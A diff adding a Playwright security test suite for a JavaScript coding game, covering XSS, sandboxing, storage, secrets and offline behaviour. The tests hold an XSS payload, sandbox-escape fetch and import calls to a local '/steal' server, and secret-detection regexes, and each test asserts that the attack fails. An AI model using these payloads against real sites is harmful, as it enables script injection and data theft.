@@ -1,0 +1,238 @@
+// Attacks a local copy of the game, one checklist section after the other.
+// Each section must pass before the next one starts. Run: npm ci && npm test
+const { chromium } = require('playwright-core');
+const http = require('http'), fs = require('fs'), path = require('path'), assert = require('assert/strict');
+const ROOT = path.join(__dirname, '..');
+const TYPES = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.png': 'image/png', '.woff2': 'font/woff2', '.json': 'application/json', '.webmanifest': 'application/manifest+json' };
+const files = (d = ROOT) => fs.readdirSync(d, { withFileTypes: true }).flatMap(e => ['.git', 'node_modules'].includes(e.name) ? [] : e.isDirectory() ? files(path.join(d, e.name)) : [path.join(d, e.name)]);
+const read = f => fs.readFileSync(path.join(ROOT, f), 'utf8');
+const site = files().map(f => path.relative(ROOT, f)).filter(f => /\.(html|js|css)$/.test(f) && !f.startsWith('tests'));
+const EVIL = '<img src=x onerror=window.PWN=1>';
+
+const outside = []; // every request that reaches the "other website"
+const listen = f => new Promise(r => { const s = http.createServer(f).listen(0, '127.0.0.1', () => r(`http://127.0.0.1:${s.address().port}/`)); });
+
+(async () => {
+  const other = await listen((q, r) => { outside.push(q.url); r.writeHead(200, { 'content-type': 'text/html', 'access-control-allow-origin': '*' }); r.end(`<iframe src="${decodeURIComponent(q.url.slice(2))}"></iframe>`); });
+  let down = false, changed = ''; // for the offline section
+  const game = await listen((q, r) => {
+    if (down) return q.socket.destroy();
+    const f = path.join(ROOT, q.url === '/' ? 'index.html' : path.normalize(q.url.split('?')[0]));
+    if (!fs.existsSync(f)) { r.writeHead(404); return r.end(); }
+    r.writeHead(200, { 'content-type': TYPES[path.extname(f)] || 'text/plain' }); r.end(changed && f.endsWith('app.js') ? read('js/app.js').replace('<h1>Dive into JavaScript</h1>', `<h1>${changed}</h1>`) : fs.readFileSync(f));
+  });
+  const browser = await chromium.launch(process.env.CHROME ? { executablePath: process.env.CHROME } : { channel: 'chrome' });
+  const ctx = await browser.newContext({ serviceWorkers: 'block' }), page = await ctx.newPage(), errors = [], asked = [];
+  page.on('pageerror', e => errors.push(e.message));
+  page.on('console', m => { if (m.type() === 'error') errors.push(m.text()); });
+  page.on('request', r => asked.push(r.url()));
+  const open = async (hash = '') => { await page.goto('about:blank'); await page.goto(game + hash); await page.waitForSelector('.hero, .level', { timeout: 8000 }); };
+  const pwned = () => page.evaluate(() => window.PWN);
+  // Runs code through the real page, the way a player does.
+  const play = async code => {
+    await page.fill('#src', code); await page.click('#run');
+    await page.waitForFunction(() => !document.querySelector('#run').disabled && document.querySelector('#out').innerHTML, null, { timeout: 15000 });
+    await page.waitForTimeout(150);
+    return page.evaluate(() => document.querySelector('#out').innerText);
+  };
+
+  const sections = [
+    ['1 Transport: the game loads nothing over plain HTTP', async () => {
+      for (const f of site) assert.ok(!/["'(]http:\/\/(?!www\.w3\.org)/.test(read(f)), f);
+    }],
+    ['2 Sessions: no cookies and no password fields', async () => {
+      await open(); assert.equal((await ctx.cookies()).length, 0);
+      for (const f of ['index.html', 'js/app.js']) assert.ok(!/type="password"|document\.cookie/.test(read(f)), f);
+    }],
+    ['3 Authorization: an address cannot open a locked level', async () => {
+      const id = await page.evaluate(() => LEVELS[1].id);
+      await open('#' + id); assert.equal(await page.locator('.level').count(), 0);
+      // A new player can open only the first level: every zone waits for the one before it.
+      assert.equal(await page.locator('.path a[href]').count(), 1);
+      const first = await page.evaluate(() => ZONES[1].levels[0].id);
+      await open('#' + first); assert.equal(await page.locator('.level').count(), 0);
+      const put = ids => page.evaluate(ids => localStorage.setItem('deepjs1', JSON.stringify({ done: Object.fromEntries(ids.map(i => [i, 3])) })), ids);
+      const links = () => page.evaluate(() => [...document.querySelectorAll('.path a[href]')].map(a => a.hash.slice(1)));
+      await put(await page.evaluate(() => ZONES[0].levels.map(l => l.id))); await open('#' + first); assert.equal(await page.locator('.level').count(), 1);
+      // Someone who solved levels before new ones came between them keeps them open, and continues at the first new one.
+      const old = ['commands', 'arguments', 'variables', 'numbers', 'strings', 'functions', 'return', 'arrays'];
+      await put(old); await open(); const now = await links();
+      for (const i of old) assert.ok(now.includes(i), i);
+      assert.equal(await page.getAttribute('.hero .go', 'href'), '#bug-basics'); assert.ok(now.includes('bug-basics') && !now.includes('types') && !now.includes('proj-files'));
+      await page.evaluate(() => localStorage.clear());
+    }],
+    ['4 Input: bad saved data is dropped, good data is kept', async () => {
+      await page.evaluate(evil => {
+        const d = new Date(), day = `${d.getFullYear()}-${String(d.getMonth() + 1).padStart(2, '0')}-${String(d.getDate()).padStart(2, '0')}`, [a, b] = LEVELS;
+        localStorage.setItem('deepjs1', JSON.stringify({ done: { [a.id]: '">' + evil, [b.id]: 2 }, days: { [day]: evil }, help: { [a.id]: evil }, code: { free: 'keep me', [a.id]: 5 } }));
+      }, EVIL);
+      await open(); await page.waitForTimeout(200);
+      assert.equal(await pwned(), undefined); assert.equal(await page.locator('a.done').count(), 1);
+      await open('#free'); assert.equal(await page.inputValue('#src'), 'keep me');
+      assert.equal(await page.getAttribute('#src', 'maxlength'), '20000');
+    }],
+    ['5 XSS: strict policy, no page errors, and HTML from a player stays text', async () => {
+      const csp = await page.getAttribute('meta[http-equiv="Content-Security-Policy"]', 'content');
+      // The page may ask only for the files that search engines and PageSpeed look for. Everything else stays closed.
+      const home = 'https://elsayed-mohamed95.github.io/', asks = ['robots.txt', 'llms.txt', '.well-known/ai-catalog.json', '.well-known/ard.json'].map(f => home + f).join(' ');
+      assert.ok(csp.includes("default-src 'none'") && csp.includes(`connect-src ${asks};`) && !/unsafe|\*|https?:/.test(csp.replace(asks, '')), csp);
+      assert.equal(await page.getAttribute('meta[name=referrer]', 'content'), 'no-referrer');
+      await open('#free'); assert.deepEqual(errors, []);
+      assert.ok((await play(`console.log(${JSON.stringify(EVIL)}); throw new Error(${JSON.stringify(EVIL)})`)).includes('<img'));
+      assert.equal(await pwned(), undefined);
+      assert.match(await play(`self.postMessage({ err: { name: "E", msg: "hi", line: ${JSON.stringify(EVIL)} } })`), /not a function/);
+      const safe = await page.evaluate(evil => safeResult({ results: [{ t: evil, ok: 'yes' }], trace: [['a', 1.5]], err: { msg: {}, line: evil } }), EVIL);
+      assert.equal(safe.err.line, 0); assert.equal(safe.results[0].ok, false); assert.deepEqual(safe.trace, [[0, 0, 0]]);
+      const p = await ctx.newPage(); await p.goto(other + '?' + encodeURIComponent(game)); // another site frames the game
+      const inside = p.frameLocator('iframe'); await inside.getByText('Open the game').waitFor();
+      assert.equal(await inside.locator('.hero, .level, #src').count(), 0); await p.close(); outside.length = 0;
+      // All styles live in css/, so no page has a style attribute or a style tag.
+      for (const f of site.filter(f => f !== 'js/levels.js' && !f.endsWith('.css'))) assert.ok(!/\sstyle=["'`]|<style/.test(read(f)), f);
+    }],
+    ['6 CSRF: the page has no forms and cannot send any', async () => {
+      assert.equal(await page.locator('form').count(), 0);
+      assert.ok((await page.getAttribute('meta[http-equiv="Content-Security-Policy"]', 'content')).includes("form-action 'none'"));
+    }],
+    ['7 Backend: the game asks no server for anything but its own files', async () => {
+      assert.deepEqual(asked.filter(u => !u.startsWith(game) && !u.startsWith('blob:') && u !== 'about:blank'), []);
+    }],
+    ['8 Client: player code cannot reach the network, storage or other tabs', async () => {
+      await open('#free');
+      const names = ['postMessage', 'fetch', 'XMLHttpRequest', 'WebSocket', 'WebTransport', 'EventSource', 'importScripts', 'indexedDB', 'caches', 'navigator', 'BroadcastChannel', 'MessageChannel', 'Worker'];
+      assert.match(await play(`const left = []; for (const n of ${JSON.stringify(names)}) for (let o = globalThis; o; o = Object.getPrototypeOf(o)) { const d = Object.getOwnPropertyDescriptor(o, n); if (d && (d.get || d.value !== undefined)) left.push(n); } console.log("left:" + left.join() + ".")`), /left:\./);
+      assert.match(await play(`try { await import("${other}steal"); console.log("reached"); } catch { console.log("blocked"); }`), /blocked/);
+      // Project levels have a practice fetch. It must never become a real one.
+      const real = await page.evaluate(async u => { const l = LEVELS.find(x => x.id === 'proj-load'), [data] = cutFiles(l.f, l.a); return runCode(l, packFiles(l.f, [data, `const r = await fetch("${u}steal"); console.log(r.status);\ntry { await import("${u}steal"); console.log("reached"); } catch { console.log("blocked"); }`])); }, other);
+      assert.deepEqual(real.logs, ['404', 'blocked']);
+      assert.deepEqual(outside, []);
+    }],
+    ['9 Supply chain: no outside code in the game, exact versions in the tests', async () => {
+      assert.ok(!/(src|href)="(https?:)?\/\//.test(read('index.html')) && !/@import|url\(["']?https?:/.test(read('css/style.css') + read('css/fonts.css')));
+      for (const v of Object.values(require('./package.json').dependencies)) assert.match(v, /^\d+\.\d+\.\d+$/);
+      for (const m of read('.github/workflows/security.yml').matchAll(/uses:.*@(\S+)/g)) assert.match(m[1], /^[0-9a-f]{40}$/);
+    }],
+    ['10 Privacy: only one saved item, and Reset deletes the progress', async () => {
+      await open(); assert.deepEqual(await page.evaluate(() => Object.keys(localStorage)), ['deepjs1']);
+      await page.click('#wipe'); await page.click('#wipe');
+      assert.deepEqual(await page.evaluate(() => JSON.parse(localStorage.deepjs1)), { done: {}, code: {}, help: {}, days: {} });
+    }],
+    ['11 Overload: endless loops and huge output cannot freeze the page', async () => {
+      await open('#free');
+      assert.match(await play('while (true) {}'), /too long/);
+      const t = Date.now(); assert.ok((await play('const s = "x".repeat(5e7); for (let i = 0; i < 300; i++) console.log(s)')).length < 120000);
+      assert.ok((await play('throw new Error("y".repeat(5e7))')).length < 30000); assert.ok(Date.now() - t < 10000);
+    }],
+    ['12 Incidents: the plan exists', async () => { assert.match(read('SECURITY.md'), /If something goes wrong/); }],
+    ['13 Hygiene: no secrets or key files in the repository', async () => {
+      for (const f of files()) {
+        assert.ok(!/\.(p12|jks|keystore|pem|key|env|apk)$|signing-password/.test(f) || f === path.join(ROOT, 'app', 'DeepJS.apk'), f);
+        if (/\.(js|json|html|css|md|yml)$/.test(f)) assert.ok(!/-----BEGIN [A-Z ]*PRIVATE|gh[pousr]_[A-Za-z0-9]{30}|AKIA[0-9A-Z]{16}|AIza[\w-]{35}/.test(fs.readFileSync(f, 'utf8')), f);
+      }
+    }],
+    ['14 Game: all levels work, empty answers lose, and a real win is saved', async () => {
+      const r = await page.evaluate(async () => Promise.all(LEVELS.map(async l => [l.id, (await runCode(l, l.a)).win, (await runCode(l, l.s)).win])));
+      assert.equal(r.length, 114); assert.equal(new Set(r.map(x => x[0])).size, r.length); assert.deepEqual(r.filter(x => !x[1] || x[2]), []);
+      const [id, answer] = await page.evaluate(() => [LEVELS[0].id, LEVELS[0].a]);
+      await open('#' + id); await page.fill('#src', answer); await page.click('#run'); await page.waitForSelector('.win', { timeout: 15000 });
+      await open(); assert.equal(await page.locator('a.done').count(), 1);
+      assert.equal(await page.evaluate(() => getComputedStyle(document.querySelector('.meter i')).width !== '0px' && getComputedStyle(document.querySelector('.zone')).getPropertyValue('--z') !== ''), true);
+      if (process.env.SHOTS) { await page.screenshot({ path: process.env.SHOTS + '/map.png', fullPage: false }); await page.locator('.zone').first().screenshot({ path: process.env.SHOTS + '/zone.png' }); await page.locator('#progress').screenshot({ path: process.env.SHOTS + '/progress.png' }); }
+    }],
+    ['15 Files: tabs keep each file, and errors name the right file and line', async () => {
+      await page.evaluate(() => { const l = LEVELS.find(x => x.id === 'proj-app'), S = { done: {} }; for (const x of l.zone.levels) if (x !== l) S.done[x.id] = 3; localStorage.setItem('deepjs1', JSON.stringify(S)); });
+      await open('#proj-app');
+      const tab = n => page.click(`#tabs button:nth-child(${n})`), l = await page.evaluate(() => { const l = LEVELS.find(x => x.id === 'proj-app'); return cutFiles(l.f, l.a); });
+      const run = async () => { await page.click('#run'); await page.waitForFunction(() => !document.querySelector('#run').disabled && document.querySelector('#out').innerHTML, null, { timeout: 15000 }); return page.evaluate(() => document.querySelector('#out').innerText); };
+      await tab(2); await page.fill('#src', 'export const showFish = 1;\nboom();\n'); await tab(1);
+      assert.match(await run(), /Line 2 of page\.js/); assert.equal(await page.getAttribute('#tabs button:nth-child(2)', 'aria-pressed'), 'true');
+      await page.fill('#src', 'export function showFish( {\n'); assert.match(await run(), /of page\.js/);
+      await page.fill('#src', l[1].replace('export ', '')); assert.match(await run(), /page\.js does not export "showFish"/);
+      await tab(2); await page.fill('#src', l[1]); await tab(3); await page.fill('#src', l[2]);
+      await open('#proj-app'); await tab(3); assert.equal(await page.inputValue('#src'), l[2]);
+      await run(); await page.waitForSelector('.win a[href="project/guide.html"]', { timeout: 8000 });
+      if (process.env.SHOTS) await page.screenshot({ path: process.env.SHOTS + '/project.png', fullPage: true });
+    }],
+    ['16 Real project: it is the answer of the last level, it works, and it says sorry when loading fails', async () => {
+      const want = await page.evaluate(() => { const l = LEVELS.find(x => x.id === 'proj-app'); return cutFiles(l.f, l.a); });
+      assert.deepEqual(['data.js', 'page.js', 'main.js'].map(f => read('project/' + f)), want);
+      errors.length = 0;
+      await page.goto(game + 'project/index.html'); await page.getByText('5 fish found').waitFor();
+      await page.fill('#word', 'eel'); await page.click('#go'); assert.deepEqual(await page.locator('li').allInnerTexts(), ['Gulper eel, 1500 m']);
+      await page.goto(game + 'project/guide.html'); await page.waitForFunction(() => document.querySelectorAll('#files pre').length === 6 && document.querySelectorAll('#files pre')[5].textContent);
+      assert.equal(await page.locator('#files pre').nth(4).textContent(), want[2]); assert.deepEqual(errors, []);
+      if (process.env.SHOTS) await page.screenshot({ path: process.env.SHOTS + '/guide.png', fullPage: true });
+      await page.route('**/fish.json', r => r.fulfill({ status: 500 })); await page.goto(game + 'project/index.html'); await page.getByText('Sorry, the fish did not load.').waitFor(); await page.unroute('**/fish.json');
+    }],
+    ['17 Phone apps: the right offer for each device, once, and never inside the app', async () => {
+      const UA = { android: 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Mobile Safari/537.36', iphone: 'Mozilla/5.0 (iPhone; CPU iPhone OS 18_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/26.0 Mobile/15E148 Safari/604.1' };
+      const visit = async (kind, first) => { const c = await browser.newContext({ userAgent: UA[kind], viewport: { width: 393, height: 780 }, hasTouch: true, isMobile: true, serviceWorkers: 'block', acceptDownloads: true }); if (first) await c.addInitScript(first); const p = await c.newPage(); await p.goto(game); await p.waitForSelector('.hero'); return p; };
+      const shot = async (p, n) => { if (process.env.SHOTS) await p.screenshot({ path: `${process.env.SHOTS}/${n}.png` }); };
+      await open(); assert.equal(await page.locator('.get, #getapp').count(), 0); // a computer gets no offer
+      const a = await visit('android'); await shot(a, 'android-ask');
+      const [file] = await Promise.all([a.waitForEvent('download'), a.click('.get .go')]);
+      assert.deepEqual(fs.readFileSync(await file.path()), fs.readFileSync(path.join(ROOT, 'app/DeepJS.apk')));
+      await a.getByText('Install the app').waitFor(); await shot(a, 'android-how');
+      await a.click('.get [data-app=close]'); assert.equal(await a.locator('.get').isVisible(), false);
+      await a.reload(); await a.waitForSelector('.hero'); assert.equal(await a.locator('.get').isVisible(), false);
+      await a.click('#getapp'); assert.equal(await a.locator('.get').isVisible(), true); await a.context().close();
+      const i = await visit('iphone'); await shot(i, 'iphone-ask'); assert.equal(await i.locator('.get a').count(), 0);
+      await i.click('.get .go'); await i.getByText('Add to Home Screen', { exact: true }).waitFor(); await shot(i, 'iphone-how'); await i.context().close();
+      const inside = await visit('iphone', () => Object.defineProperty(navigator, 'standalone', { value: true }));
+      assert.equal(await inside.locator('.get, #getapp').count(), 0); await inside.context().close();
+      assert.ok(Number.isInteger(JSON.parse(read('app/version.json')).versionCode));
+    }],
+    ['18 Moving progress: a copied code adds levels, keeps better ones, and bad codes are refused', async () => {
+      const put = async S => { await page.evaluate(S => localStorage.setItem('deepjs1', JSON.stringify(S)), S); await open(); await page.click('#move summary'); };
+      const saved = () => page.evaluate(() => JSON.parse(localStorage.deepjs1)), [x, y] = await page.evaluate(() => [LEVELS[0].id, LEVELS[1].id]);
+      await put({ done: { [x]: 3, [y]: 1 }, code: { [x]: 'const fish = "🐟 سمكة";' }, days: { '2026-01-01': 2 } });
+      await page.click('#pcopy'); const code = await page.inputValue('#pcode'); assert.match(code, /^DEEPJS:/);
+      await put({ done: { [x]: 1, [y]: 2 } });
+      for (const bad of ['', 'hello', 'DEEPJS:%%%', code.slice(0, -9)]) { await page.fill('#pcode', bad); await page.click('#padd'); await page.getByText('not a complete progress code').waitFor(); }
+      assert.deepEqual((await saved()).done, { [x]: 1, [y]: 2 });
+      await page.fill('#pcode', code); await page.click('#padd'); await page.getByText('You now have 2 solved levels').waitFor();
+      const s = await saved(); assert.deepEqual(s.done, { [x]: 3, [y]: 2 }); assert.match(s.code[x], /سمكة/); assert.equal(s.days['2026-01-01'], 2);
+      const evil = 'DEEPJS:' + Buffer.from(JSON.stringify({ done: { [x]: EVIL, [EVIL]: 3 }, code: { [EVIL]: 'x' } })).toString('base64');
+      await page.fill('#pcode', evil); await page.click('#padd'); await page.waitForTimeout(200); assert.equal(await pwned(), undefined); assert.deepEqual((await saved()).done, s.done);
+      await page.evaluate(() => localStorage.clear());
+    }],
+    ['19 Offline: the whole game opens without internet, and changes arrive with it', async () => {
+      const list = read('sw.js').match(/FILES = \[([\s\S]*?)\]/)[1].match(/'[^']+'/g).map(f => f.slice(1, -1));
+      const need = files().map(f => path.relative(ROOT, f)).filter(f => /\.(html|js|css|json|png|woff2|webmanifest)$/.test(f) && f !== 'sw.js' && !/^(app|tests)\//.test(f));
+      assert.deepEqual(list.filter(f => f !== './').sort(), need.sort());
+      const c = await browser.newContext(), p = await c.newPage(); await p.goto(game); await p.evaluate(() => navigator.serviceWorker.ready); await p.reload(); await p.waitForSelector('.hero');
+      assert.equal(await p.evaluate(async () => !!navigator.serviceWorker.controller && (await caches.open('deepjs').then(c => c.keys())).some(r => r.url.includes('/app/'))), false);
+      down = true;
+      await p.goto(game); await p.waitForSelector('.hero'); await p.goto(game + 'project/guide.html'); await p.waitForFunction(() => document.querySelectorAll('#files pre').length === 6);
+      await p.goto(game + '#free'); await p.fill('#src', 'console.log(6 * 7)'); await p.click('#run'); await p.getByText('42', { exact: true }).waitFor();
+      down = false; changed = 'Changed title';
+      await p.goto('about:blank'); await p.goto(game); await p.waitForFunction(() => document.querySelector('.hero h1')?.textContent === 'Changed title'); changed = ''; await c.close();
+    }],
+    ['20 Back to top: the button appears after scrolling down and goes back up, also with the keyboard', async () => {
+      for (const viewport of [{ width: 393, height: 780 }, { width: 1280, height: 800 }]) {
+        const c = await browser.newContext({ viewport, serviceWorkers: 'block', reducedMotion: 'reduce' }), p = await c.newPage(), up = p.locator('#up');
+        await p.goto(game); await p.waitForSelector('.hero'); assert.equal(await up.isVisible(), false);
+        // The text in index.html, shown while the scripts load, is the same as on the finished map.
+        for (const e of ['h1', 'p']) assert.equal(read('index.html').match(new RegExp(`<header class="boot">.*?<${e}>(.*?)</${e}>`))[1], await p.locator(`.hero ${e}`).textContent());
+        for (const go of [() => up.click(), () => up.press('Enter')]) {
+          await p.evaluate(() => scrollTo(0, document.body.scrollHeight)); await up.waitFor();
+          await p.click('#wipe', { trial: true }); // the button does not cover the last button of the page
+          await go(); await p.waitForFunction(() => scrollY === 0); await up.waitFor({ state: 'hidden' });
+          assert.equal(await p.evaluate(() => document.activeElement.className), 'btn go');
+        }
+        await c.close();
+      }
+    }],
+    ['21 Keyboard: a new page starts at its title, and Escape then Tab leaves the editor', async () => {
+      const at = () => page.evaluate(() => document.activeElement.id || document.activeElement.tagName);
+      await open(); await page.press('.path a[href]', 'Enter'); await page.waitForSelector('.level'); assert.equal(await at(), 'H1');
+      assert.match(await page.locator('#' + await page.getAttribute('#src', 'aria-describedby')).textContent(), /Escape, then Tab/);
+      await page.focus('#src'); await page.keyboard.press('Escape'); await page.keyboard.press('Tab'); assert.equal(await at(), 'run');
+      await page.press('.bar a', 'Enter'); await page.waitForSelector('.hero'); assert.equal(await at(), 'H1');
+    }],
+  ];
+  let bad = 0;
+  for (const [name, check] of sections) {
+    try { await check(); console.log('PASS', name); } catch (e) { console.log('FAIL', name, '\n', e.message, '\nStopped here. Fix this before the next section.'); bad = 1; break; }
+  }
+  await browser.close(); process.exit(bad);
+})();
